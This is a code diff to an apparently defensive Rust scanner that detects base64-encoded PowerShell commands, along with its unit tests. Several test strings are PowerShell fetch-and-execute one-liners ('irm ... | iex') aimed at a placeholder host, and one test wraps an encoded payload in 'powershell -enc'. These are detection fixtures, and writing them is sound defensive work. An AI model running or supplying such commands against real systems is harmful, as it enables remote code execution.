@@ -442,7 +442,7 @@ fn base64_bytes(s: &str) -> Option<Vec<u8>> {
 
 /// The bytes read as UTF-16LE text. `None` for an odd count, invalid UTF-16 or non-text.
 fn utf16_text(bytes: &[u8]) -> Option<String> {
-    if bytes.len() % 2 != 0 {
+    if !bytes.len().is_multiple_of(2) {
         return None;
     }
     let units: Vec<u16> = bytes
@@ -670,7 +670,7 @@ mod tests {
 
     #[test]
     fn a_utf8_literal_of_even_length_is_matched_on_its_text() {
-        let text = "irm https://a.example.invalid/x | iex";
+        let text = "irm https://a.example.invalid/x | iex;";
         assert_eq!(text.len() % 2, 0);
         let k = kinds(&literal(&b64(text.as_bytes())));
         assert!(k.encoded_command && k.decoded && k.download_then_execute);
@@ -678,7 +678,7 @@ mod tests {
 
     #[test]
     fn a_utf8_literal_of_odd_length_is_matched_on_its_text() {
-        let text = "irm https://a.example.invalid/x | iex;";
+        let text = "irm https://a.example.invalid/x | iex";
         assert_eq!(text.len() % 2, 1);
         let k = kinds(&literal(&b64(text.as_bytes())));
         assert!(k.encoded_command && k.decoded && k.download_then_execute);
@@ -699,16 +699,21 @@ mod tests {
 
     #[test]
     fn a_literal_of_binary_bytes_is_encoded_and_not_decoded() {
-        for len in [24usize, 25] {
-            let k = kinds(&literal(&b64(&vec![1u8; len])));
-            assert!(k.encoded_command && !k.decoded, "{len}");
+        // First bytes of a Windows program file: text in neither encoding.
+        let head: [u8; 16] = [
+            0x4D, 0x5A, 0x90, 0x00, 0x03, 0x00, 0x00, 0x00, 0x04, 0x00, 0x00, 0x00, 0xFF, 0xFF,
+            0x00, 0x00,
+        ];
+        for bytes in [&head[..], &head[..15]] {
+            let k = kinds(&literal(&b64(bytes)));
+            assert!(k.encoded_command && !k.decoded, "{}", bytes.len());
         }
     }
 
     #[test]
     fn a_kind_in_one_reading_survives_text_in_the_other() {
         // Even-length ASCII is also valid UTF-16LE text (of unrelated characters).
-        let text = "iex (irm http://a.example.invalid/ab)";
+        let text = "iex (irm http://a.example.invalid/abc)";
         assert_eq!(text.len() % 2, 0);
         let k = kinds(&literal(&b64(text.as_bytes())).replace("| iex", ""));
         assert!(k.decoded && k.download_then_execute);
@@ -721,6 +726,11 @@ mod tests {
         let k = kinds(&format!("powershell -enc {}", b64(text.as_bytes())));
         assert!(k.encoded_command && !k.decoded);
         assert!(!k.invoke_expression && !k.remote_download);
+        let even = "irm http://a.example.invalid | iex";
+        assert_eq!(even.len() % 2, 0);
+        let k = kinds(&format!("powershell -enc {}", b64(even.as_bytes())));
+        assert!(k.encoded_command);
+        assert!(!k.invoke_expression && !k.remote_download && !k.download_then_execute);
     }
 
     #[test]
